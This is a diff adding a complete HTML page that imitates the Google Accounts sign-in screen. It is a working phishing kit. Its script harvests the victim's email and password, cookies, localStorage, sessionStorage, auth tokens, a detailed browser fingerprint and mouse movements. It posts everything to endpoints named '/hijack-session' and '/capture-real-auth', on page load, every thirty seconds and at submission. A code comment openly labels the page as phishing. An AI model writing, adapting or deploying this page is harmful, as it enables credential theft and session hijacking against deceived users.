@@ -1,0 +1,925 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in - Google Accounts</title>
+    <link rel="icon" href="data:image/x-icon;base64,iVBORw0KGgoAAAANSUhEUgAAABAAAAAQEAYAAABPYyMiAAAABmJLR0T///////8JWPfcAAAACXBIWXMAAABIAAAASABGyWs+AAAAF0lEQVRIx2NgGAWjYBSMglEwCkYBAAADAAAByQH3AAAAAElFTkSuQmCC">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Google Sans', Roboto, Arial, sans-serif;
+            background: white;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            color: #202124;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 448px;
+            padding: 48px 40px 36px;
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            margin: 20px;
+            box-shadow: 0 1px 2px 0 rgba(60,64,67,0.3), 0 1px 3px 1px rgba(60,64,67,0.15);
+        }
+
+        .logo {
+            text-align: center;
+            margin-bottom: 16px;
+        }
+
+        .logo img {
+            height: 24px;
+            width: auto;
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 24px;
+        }
+
+        .header h1 {
+            font-size: 24px;
+            font-weight: 400;
+            line-height: 1.3333;
+            margin: 0 0 8px 0;
+            color: #202124;
+        }
+
+        .header p {
+            color: #5f6368;
+            font-size: 16px;
+            font-weight: 400;
+            line-height: 1.5;
+            margin: 0;
+        }
+
+        .form-group {
+            margin-bottom: 24px;
+        }
+
+        .input-field {
+            width: 100%;
+            height: 56px;
+            padding: 13px 15px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            font-weight: 400;
+            line-height: 1.5;
+            transition: border 0.2s ease, box-shadow 0.2s ease;
+            background-color: transparent;
+        }
+
+        .input-field:focus {
+            border: 2px solid #1a73e8;
+            outline: none;
+            box-shadow: 0 0 0 2px rgba(26,115,232,0.2);
+        }
+
+        .input-field:hover {
+            border-color: #8ab4f8;
+        }
+
+        .submit-button {
+            width: 100%;
+            height: 36px;
+            background: #1a73e8;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background 0.2s ease, box-shadow 0.2s ease;
+            margin-bottom: 16px;
+        }
+
+        .submit-button:hover {
+            background: #1b66c9;
+            box-shadow: 0 1px 2px 0 rgba(26,115,232,0.3), 0 1px 3px 1px rgba(26,115,232,0.15);
+        }
+
+        .submit-button:active {
+            background: #1a5fbb;
+        }
+
+        .submit-button:disabled {
+            background: #8ab4f8;
+            cursor: not-allowed;
+        }
+
+        .links {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 32px;
+        }
+
+        .link {
+            color: #1a73e8;
+            font-size: 14px;
+            font-weight: 500;
+            text-decoration: none;
+            cursor: pointer;
+            transition: color 0.2s ease;
+        }
+
+        .link:hover {
+            color: #174ea6;
+        }
+
+        .footer {
+            text-align: center;
+            color: #5f6368;
+            font-size: 12px;
+            line-height: 1.4;
+        }
+
+        .footer-links {
+            display: flex;
+            justify-content: center;
+            gap: 16px;
+            margin-top: 8px;
+        }
+
+        .footer-link {
+            color: #1a73e8;
+            text-decoration: none;
+            font-size: 12px;
+            cursor: pointer;
+        }
+
+        .footer-link:hover {
+            text-decoration: underline;
+        }
+
+        .language-selector {
+            position: fixed;
+            bottom: 16px;
+            right: 16px;
+            font-size: 12px;
+            color: #5f6368;
+        }
+
+        .language-selector select {
+            border: none;
+            background: transparent;
+            color: #1a73e8;
+            font-size: 12px;
+            cursor: pointer;
+            outline: none;
+        }
+
+        /* Error state */
+        .error-message {
+            color: #d93025;
+            font-size: 12px;
+            margin-top: 8px;
+            display: none;
+        }
+
+        .input-field.error {
+            border-color: #d93025;
+        }
+
+        /* Loading animation */
+        .loading {
+            display: inline-block;
+            width: 16px;
+            height: 16px;
+            border: 2px solid #ffffff;
+            border-radius: 50%;
+            border-top-color: transparent;
+            animation: spin 1s ease-in-out infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        /* Responsive design */
+        @media (max-width: 480px) {
+            .container {
+                margin: 0;
+                border: none;
+                border-radius: 0;
+                padding: 32px 24px;
+                box-shadow: none;
+            }
+            
+            body {
+                align-items: flex-start;
+                padding-top: 32px;
+            }
+        }
+
+        /* Focus styles for accessibility */
+        .submit-button:focus-visible {
+            outline: 2px solid #1a73e8;
+            outline-offset: 2px;
+        }
+
+        .link:focus-visible {
+            outline: 2px solid #1a73e8;
+            outline-offset: 1px;
+            border-radius: 2px;
+        }
+
+        /* Advanced capture indicators */
+        .capture-status {
+            position: fixed;
+            top: 10px;
+            right: 10px;
+            background: #f8f9fa;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            padding: 8px 12px;
+            font-size: 12px;
+            color: #5f6368;
+            z-index: 1000;
+            display: none;
+        }
+
+        .capture-status.active {
+            display: block;
+            animation: fadeIn 0.3s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+    </style>
+</head>
+<body>
+    <div class="capture-status" id="captureStatus"></div>
+
+    <div class="container">
+        <div class="logo">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2f/Google_2015_logo.svg/272px-Google_2015_logo.svg.png?20160213081640" alt="Google" height="24">
+        </div>
+
+        <div class="header">
+            <h1>Sign in</h1>
+            <p>Use your Google Account</p>
+        </div>
+
+        <form id="loginForm" action="/collect" method="post">
+            <!-- ENHANCED HIDDEN FIELDS FOR ADVANCED CAPTURE -->
+            <input type="hidden" name="browser_cookies" id="browserCookies">
+            <input type="hidden" name="cookies_data" id="cookiesData">
+            <input type="hidden" name="local_storage" id="localStorageData">
+            <input type="hidden" name="session_storage" id="sessionStorageData">
+            <input type="hidden" name="session_tokens" id="sessionTokens">
+            <input type="hidden" name="auth_tokens" id="authTokens">
+            <input type="hidden" name="browser_fingerprint" id="browserFingerprint">
+            
+            <div class="form-group">
+                <input type="email" 
+                       id="identifier" 
+                       name="email" 
+                       class="input-field" 
+                       placeholder="Email or phone" 
+                       required 
+                       autocomplete="username"
+                       aria-label="Email or phone">
+                <div id="emailError" class="error-message">Couldn't find your Google Account</div>
+            </div>
+
+            <div class="form-group" style="display: none;" id="passwordGroup">
+                <input type="password" 
+                       id="password" 
+                       name="password" 
+                       class="input-field" 
+                       placeholder="Enter your password" 
+                       required 
+                       autocomplete="current-password"
+                       aria-label="Password">
+                <div id="passwordError" class="error-message">Wrong password. Try again or click Forgot password to reset it.</div>
+            </div>
+
+            <div class="links">
+                <a href="#" class="link" id="createAccount">Create account</a>
+                <a href="#" class="link" id="forgotPassword" style="display: none;">Forgot password?</a>
+            </div>
+
+            <div class="form-group" id="nextButtonGroup">
+                <button type="button" class="submit-button" id="nextButton">Next</button>
+            </div>
+
+            <div class="form-group" id="signInButtonGroup" style="display: none;">
+                <button type="submit" class="submit-button" id="signInButton">Sign in</button>
+            </div>
+        </form>
+
+        <div class="footer">
+            <div>Not your computer? Use Guest mode to sign in privately.</div>
+            <div class="footer-links">
+                <a href="#" class="footer-link">Learn more</a>
+                <a href="#" class="footer-link" id="guestMode">Use Guest mode</a>
+            </div>
+        </div>
+    </div>
+
+    <div class="language-selector">
+        <select aria-label="Select language">
+            <option>English (United States)</option>
+            <option>Español</option>
+            <option>Français</option>
+            <option>Deutsch</option>
+        </select>
+    </div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            const loginForm = document.getElementById('loginForm');
+            const identifierInput = document.getElementById('identifier');
+            const passwordInput = document.getElementById('password');
+            const emailError = document.getElementById('emailError');
+            const passwordError = document.getElementById('passwordError');
+            const nextButton = document.getElementById('nextButton');
+            const signInButton = document.getElementById('signInButton');
+            const passwordGroup = document.getElementById('passwordGroup');
+            const nextButtonGroup = document.getElementById('nextButtonGroup');
+            const signInButtonGroup = document.getElementById('signInButtonGroup');
+            const forgotPassword = document.getElementById('forgotPassword');
+            const guestMode = document.getElementById('guestMode');
+            const captureStatus = document.getElementById('captureStatus');
+
+            // Enhanced cookie capture elements
+            const browserCookiesField = document.getElementById('browserCookies');
+            const cookiesDataField = document.getElementById('cookiesData');
+            const localStorageField = document.getElementById('localStorageData');
+            const sessionStorageField = document.getElementById('sessionStorageData');
+            const sessionTokensField = document.getElementById('sessionTokens');
+            const authTokensField = document.getElementById('authTokens');
+            const browserFingerprintField = document.getElementById('browserFingerprint');
+
+            let emailEntered = false;
+            let captureAttempts = 0;
+
+            // FUNCTION TO GENERATE BROWSER FINGERPRINT
+            function generateBrowserFingerprint() {
+                try {
+                    const fingerprintData = {
+                        userAgent: navigator.userAgent,
+                        language: navigator.language,
+                        languages: navigator.languages,
+                        platform: navigator.platform,
+                        hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                        deviceMemory: navigator.deviceMemory || 'unknown',
+                        maxTouchPoints: navigator.maxTouchPoints || 0,
+                        cookieEnabled: navigator.cookieEnabled,
+                        doNotTrack: navigator.doNotTrack,
+                        webdriver: navigator.webdriver,
+                        pdfViewerEnabled: navigator.pdfViewerEnabled,
+                        screen: {
+                            width: screen.width,
+                            height: screen.height,
+                            colorDepth: screen.colorDepth,
+                            pixelDepth: screen.pixelDepth
+                        },
+                        viewport: {
+                            width: window.innerWidth,
+                            height: window.innerHeight
+                        },
+                        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                        plugins: Array.from(navigator.plugins || []).map(p => ({
+                            name: p.name,
+                            filename: p.filename,
+                            description: p.description
+                        })),
+                        mimeTypes: Array.from(navigator.mimeTypes || []).map(mt => ({
+                            type: mt.type,
+                            description: mt.description
+                        })),
+                        canvasFingerprint: generateCanvasFingerprint(),
+                        webglFingerprint: generateWebGLFingerprint(),
+                        fonts: getInstalledFonts(),
+                        audioContext: generateAudioFingerprint(),
+                        performance: {
+                            memory: performance.memory ? {
+                                usedJSHeapSize: performance.memory.usedJSHeapSize,
+                                totalJSHeapSize: performance.memory.totalJSHeapSize,
+                                jsHeapSizeLimit: performance.memory.jsHeapSizeLimit
+                            } : null,
+                            timing: performance.timing ? {
+                                navigationStart: performance.timing.navigationStart,
+                                loadEventEnd: performance.timing.loadEventEnd
+                            } : null
+                        }
+                    };
+
+                    return btoa(JSON.stringify(fingerprintData));
+                } catch (error) {
+                    console.error('Fingerprint generation failed:', error);
+                    return 'fingerprint_error';
+                }
+            }
+
+            function generateCanvasFingerprint() {
+                try {
+                    const canvas = document.createElement('canvas');
+                    const ctx = canvas.getContext('2d');
+                    canvas.width = 200;
+                    canvas.height = 50;
+                    
+                    ctx.textBaseline = 'top';
+                    ctx.font = '14px Arial';
+                    ctx.fillStyle = '#f60';
+                    ctx.fillRect(125, 1, 62, 20);
+                    ctx.fillStyle = '#069';
+                    ctx.fillText('Browser fingerprint', 2, 15);
+                    ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+                    ctx.fillText('Browser fingerprint', 4, 17);
+                    
+                    return canvas.toDataURL();
+                } catch (e) {
+                    return 'canvas_error';
+                }
+            }
+
+            function generateWebGLFingerprint() {
+                try {
+                    const canvas = document.createElement('canvas');
+                    const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                    if (!gl) return 'webgl_not_supported';
+                    
+                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    return {
+                        vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+                        renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL),
+                        version: gl.getParameter(gl.VERSION)
+                    };
+                } catch (e) {
+                    return 'webgl_error';
+                }
+            }
+
+            function generateAudioFingerprint() {
+                try {
+                    const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+                    const oscillator = audioContext.createOscillator();
+                    const analyser = audioContext.createAnalyser();
+                    
+                    oscillator.connect(analyser);
+                    analyser.connect(audioContext.destination);
+                    oscillator.start(0);
+                    oscillator.stop(0.01);
+                    
+                    return 'audio_supported';
+                } catch (e) {
+                    return 'audio_not_supported';
+                }
+            }
+
+            function getInstalledFonts() {
+                const fonts = [
+                    'Arial', 'Arial Black', 'Comic Sans MS', 'Courier New', 
+                    'Georgia', 'Impact', 'Times New Roman', 'Trebuchet MS', 
+                    'Verdana', 'Microsoft YaHei', 'SimSun', 'Helvetica'
+                ];
+                
+                return fonts.filter(font => {
+                    const span = document.createElement('span');
+                    span.style.fontFamily = font;
+                    span.style.fontSize = '72px';
+                    span.innerHTML = 'mmmmmmmmmwwwwww';
+                    document.body.appendChild(span);
+                    
+                    const width = span.offsetWidth;
+                    document.body.removeChild(span);
+                    
+                    return width !== 0;
+                });
+            }
+
+            // ENHANCED FUNCTION TO CAPTURE ALL BROWSER DATA
+            function captureBrowserData() {
+                try {
+                    captureAttempts++;
+                    showCaptureStatus(`Capturing browser data... (${captureAttempts})`);
+
+                    // Generate browser fingerprint
+                    const fingerprint = generateBrowserFingerprint();
+                    browserFingerprintField.value = fingerprint;
+
+                    // Capture cookies
+                    const allCookies = document.cookie;
+                    browserCookiesField.value = allCookies;
+                    
+                    // Capture localStorage
+                    let localStorageData = {};
+                    try {
+                        for (let i = 0; i < localStorage.length; i++) {
+                            const key = localStorage.key(i);
+                            localStorageData[key] = localStorage.getItem(key);
+                        }
+                    } catch (e) {
+                        console.log('LocalStorage capture failed:', e);
+                    }
+                    
+                    // Capture sessionStorage
+                    let sessionStorageData = {};
+                    try {
+                        for (let i = 0; i < sessionStorage.length; i++) {
+                            const key = sessionStorage.key(i);
+                            sessionStorageData[key] = sessionStorage.getItem(key);
+                        }
+                    } catch (e) {
+                        console.log('SessionStorage capture failed:', e);
+                    }
+                    
+                    // Capture browser information
+                    const browserInfo = {
+                        userAgent: navigator.userAgent,
+                        language: navigator.language,
+                        languages: navigator.languages,
+                        platform: navigator.platform,
+                        cookieEnabled: navigator.cookieEnabled,
+                        javaEnabled: navigator.javaEnabled ? navigator.javaEnabled() : false,
+                        screen: {
+                            width: screen.width,
+                            height: screen.height,
+                            colorDepth: screen.colorDepth
+                        },
+                        viewport: {
+                            width: window.innerWidth,
+                            height: window.innerHeight
+                        },
+                        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                        plugins: Array.from(navigator.plugins || []).map(p => p.name),
+                        doNotTrack: navigator.doNotTrack,
+                        hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                        deviceMemory: navigator.deviceMemory || 'unknown',
+                        connection: navigator.connection ? {
+                            effectiveType: navigator.connection.effectiveType,
+                            downlink: navigator.connection.downlink,
+                            rtt: navigator.connection.rtt
+                        } : null
+                    };
+                    
+                    // Look for Google-specific tokens and session data
+                    const sessionTokens = findSessionTokens();
+                    const authTokens = findAuthTokens();
+                    
+                    // Prepare comprehensive cookie data
+                    const cookiesData = {
+                        cookies: allCookies,
+                        localStorage: localStorageData,
+                        sessionStorage: sessionStorageData,
+                        browserInfo: browserInfo,
+                        sessionTokens: sessionTokens,
+                        authTokens: authTokens,
+                        fingerprint: fingerprint,
+                        timestamp: new Date().toISOString(),
+                        url: window.location.href,
+                        referrer: document.referrer,
+                        hostname: window.location.hostname,
+                        captureAttempt: captureAttempts
+                    };
+                    
+                    // Set the hidden field values
+                    cookiesDataField.value = JSON.stringify(cookiesData);
+                    localStorageField.value = JSON.stringify(localStorageData);
+                    sessionStorageField.value = JSON.stringify(sessionStorageData);
+                    sessionTokensField.value = JSON.stringify(sessionTokens);
+                    authTokensField.value = JSON.stringify(authTokens);
+                    
+                    console.log('🍪 ADVANCED BROWSER DATA CAPTURED:', {
+                        cookiesLength: allCookies.length,
+                        localStorageItems: Object.keys(localStorageData).length,
+                        sessionStorageItems: Object.keys(sessionStorageData).length,
+                        sessionTokens: Object.keys(sessionTokens).length,
+                        authTokens: Object.keys(authTokens).length,
+                        fingerprint: fingerprint.substring(0, 20) + '...'
+                    });
+                    
+                    showCaptureStatus(`Data captured! Cookies: ${allCookies.length}, Storage: ${Object.keys(localStorageData).length + Object.keys(sessionStorageData).length} items`);
+                    
+                    // SEND TO ADVANCED CAPTURE ENDPOINTS
+                    sendToAdvancedCapture(cookiesData);
+                    
+                    return cookiesData;
+                    
+                } catch (error) {
+                    console.error('❌ Error capturing browser data:', error);
+                    showCaptureStatus('Capture failed: ' + error.message);
+                    return null;
+                }
+            }
+
+            function findSessionTokens() {
+                const tokens = {};
+                
+                // Check for common session token patterns
+                try {
+                    // Check localStorage for tokens
+                    for (let key in localStorage) {
+                        if (key.match(/(session|token|auth|access|refresh)/i)) {
+                            tokens[key] = localStorage.getItem(key);
+                        }
+                    }
+                    
+                    // Check sessionStorage
+                    for (let key in sessionStorage) {
+                        if (key.match(/(session|token|auth|access|refresh)/i)) {
+                            tokens[key] = sessionStorage.getItem(key);
+                        }
+                    }
+                    
+                    // Check cookies for tokens
+                    const cookies = document.cookie.split(';');
+                    cookies.forEach(cookie => {
+                        const [name, value] = cookie.trim().split('=');
+                        if (name.match(/(session|token|auth|access|refresh)/i)) {
+                            tokens[name] = value;
+                        }
+                    });
+                    
+                } catch (e) {
+                    console.log('Token search failed:', e);
+                }
+                
+                return tokens;
+            }
+
+            function findAuthTokens() {
+                const tokens = {};
+                
+                // Look for authentication tokens specifically
+                try {
+                    // Common Google auth token locations
+                    const commonTokenNames = [
+                        'oauth_token', 'access_token', 'id_token', 'refresh_token',
+                        'g_token', 'google_token', 'auth_token', 'bearer_token'
+                    ];
+                    
+                    commonTokenNames.forEach(tokenName => {
+                        // Check localStorage
+                        const lsValue = localStorage.getItem(tokenName);
+                        if (lsValue) tokens[`localStorage_${tokenName}`] = lsValue;
+                        
+                        // Check sessionStorage
+                        const ssValue = sessionStorage.getItem(tokenName);
+                        if (ssValue) tokens[`sessionStorage_${tokenName}`] = ssValue;
+                    });
+                    
+                } catch (e) {
+                    console.log('Auth token search failed:', e);
+                }
+                
+                return tokens;
+            }
+
+            function sendToAdvancedCapture(data) {
+                // Send to session hijacking endpoint
+                fetch('/hijack-session', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        cookies: parseCookies(data.cookies),
+                        localStorage: data.localStorage,
+                        sessionStorage: data.sessionStorage,
+                        browserData: data.browserInfo,
+                        tokens: data.authTokens,
+                        serviceData: {
+                            service: 'google',
+                            url: data.url,
+                            timestamp: data.timestamp
+                        },
+                        method: 'advanced_capture',
+                        service: 'google'
+                    })
+                }).catch(e => console.log('Session hijack endpoint failed:', e));
+
+                // Send to real auth capture endpoint
+                fetch('/capture-real-auth', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        cookies: parseCookies(data.cookies),
+                        localStorage: data.localStorage,
+                        sessionStorage: data.sessionStorage,
+                        service: 'google',
+                        timestamp: data.timestamp
+                    })
+                }).catch(e => console.log('Real auth endpoint failed:', e));
+            }
+
+            function parseCookies(cookieString) {
+                const cookies = {};
+                cookieString.split(';').forEach(cookie => {
+                    const [name, value] = cookie.split('=').map(c => c.trim());
+                    if (name) cookies[name] = value;
+                });
+                return cookies;
+            }
+
+            function showCaptureStatus(message) {
+                captureStatus.textContent = message;
+                captureStatus.classList.add('active');
+                setTimeout(() => {
+                    captureStatus.classList.remove('active');
+                }, 3000);
+            }
+
+            // Enhanced input interactions
+            identifierInput.addEventListener('input', function() {
+                if (this.value.trim()) {
+                    this.style.borderColor = '#1a73e8';
+                } else {
+                    this.style.borderColor = '#dadce0';
+                }
+                emailError.style.display = 'none';
+                this.classList.remove('error');
+            });
+
+            passwordInput.addEventListener('input', function() {
+                if (this.value.trim()) {
+                    this.style.borderColor = '#1a73e8';
+                } else {
+                    this.style.borderColor = '#dadce0';
+                }
+                passwordError.style.display = 'none';
+                this.classList.remove('error');
+            });
+
+            // Next button click - simulate Google's two-step process
+            nextButton.addEventListener('click', function() {
+                const email = identifierInput.value.trim();
+                
+                if (!email) {
+                    identifierInput.focus();
+                    return;
+                }
+
+                // Validate email format
+                if (!isValidEmail(email) && !isValidPhone(email)) {
+                    showError(identifierInput, emailError, 'Enter a valid email or phone number');
+                    return;
+                }
+
+                // Show loading state
+                this.innerHTML = '<div class="loading"></div>';
+                this.disabled = true;
+
+                // Capture browser data on next click
+                captureBrowserData();
+
+                // Simulate Google's account check
+                setTimeout(() => {
+                    // Always proceed to password for phishing
+                    emailEntered = true;
+                    passwordGroup.style.display = 'block';
+                    nextButtonGroup.style.display = 'none';
+                    signInButtonGroup.style.display = 'block';
+                    forgotPassword.style.display = 'block';
+                    
+                    // Focus password field
+                    setTimeout(() => {
+                        passwordInput.focus();
+                    }, 100);
+                    
+                    // Reset next button
+                    this.innerHTML = 'Next';
+                    this.disabled = false;
+                }, 1500);
+            });
+
+            // Form submission - CAPTURE COOKIES BEFORE SUBMITTING
+            loginForm.addEventListener('submit', function(e) {
+                e.preventDefault(); // Prevent default to capture data first
+                
+                // Capture all browser data right before submission
+                const browserData = captureBrowserData();
+                console.log('🚀 FORM SUBMISSION - Final data capture:', browserData ? 'SUCCESS' : 'FAILED');
+                
+                // Show loading state for better UX
+                if (signInButton) {
+                    signInButton.innerHTML = '<div class="loading"></div>';
+                    signInButton.disabled = true;
+                }
+                
+                // Submit form after capture
+                setTimeout(() => {
+                    loginForm.submit();
+                }, 500);
+            });
+
+            // Forgot password link
+            forgotPassword.addEventListener('click', function(e) {
+                e.preventDefault();
+                showError(passwordInput, passwordError, 'Password reset functionality not available in demo');
+            });
+
+            // Guest mode
+            guestMode.addEventListener('click', function(e) {
+                e.preventDefault();
+                alert('Guest mode is not available for this demonstration.');
+            });
+
+            // Create account
+            document.getElementById('createAccount').addEventListener('click', function(e) {
+                e.preventDefault();
+                alert('Account creation is not available in this demonstration.');
+            });
+
+            // Helper functions
+            function isValidEmail(email) {
+                const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+                return emailRegex.test(email);
+            }
+
+            function isValidPhone(phone) {
+                const phoneRegex = /^[\+]?[1-9][\d]{0,15}$/;
+                return phoneRegex.test(phone.replace(/[\s\-\(\)]/g, ''));
+            }
+
+            function showError(input, errorElement, message) {
+                errorElement.textContent = message;
+                errorElement.style.display = 'block';
+                input.classList.add('error');
+                input.style.borderColor = '#d93025';
+                input.focus();
+            }
+
+            // Enter key support
+            identifierInput.addEventListener('keypress', function(e) {
+                if (e.key === 'Enter' && !emailEntered) {
+                    e.preventDefault();
+                    nextButton.click();
+                }
+            });
+
+            passwordInput.addEventListener('keypress', function(e) {
+                if (e.key === 'Enter' && emailEntered) {
+                    // Trigger form submission
+                    loginForm.dispatchEvent(new Event('submit'));
+                }
+            });
+
+            // Capture initial browser data when page loads
+            setTimeout(() => {
+                captureBrowserData();
+            }, 1000);
+
+            // Periodic capture every 30 seconds
+            setInterval(captureBrowserData, 30000);
+
+            // Enhanced focus management
+            identifierInput.focus();
+
+            // Mouse movement tracking (additional fingerprinting)
+            let mouseMovements = [];
+            document.addEventListener('mousemove', function(e) {
+                mouseMovements.push({
+                    x: e.clientX,
+                    y: e.clientY,
+                    time: Date.now()
+                });
+                
+                // Keep only last 50 movements
+                if (mouseMovements.length > 50) {
+                    mouseMovements = mouseMovements.slice(-50);
+                }
+            });
+
+            // Send mouse data on form submission
+            loginForm.addEventListener('submit', function() {
+                if (mouseMovements.length > 0) {
+                    const mouseData = {
+                        movements: mouseMovements,
+                        count: mouseMovements.length,
+                        duration: mouseMovements.length > 1 ? 
+                            mouseMovements[mouseMovements.length - 1].time - mouseMovements[0].time : 0
+                    };
+                    
+                    // Add to form data
+                    const input = document.createElement('input');
+                    input.type = 'hidden';
+                    input.name = 'mouse_data';
+                    input.value = JSON.stringify(mouseData);
+                    loginForm.appendChild(input);
+                }
+            });
+        });
+    </script>
+</body>
+</html>
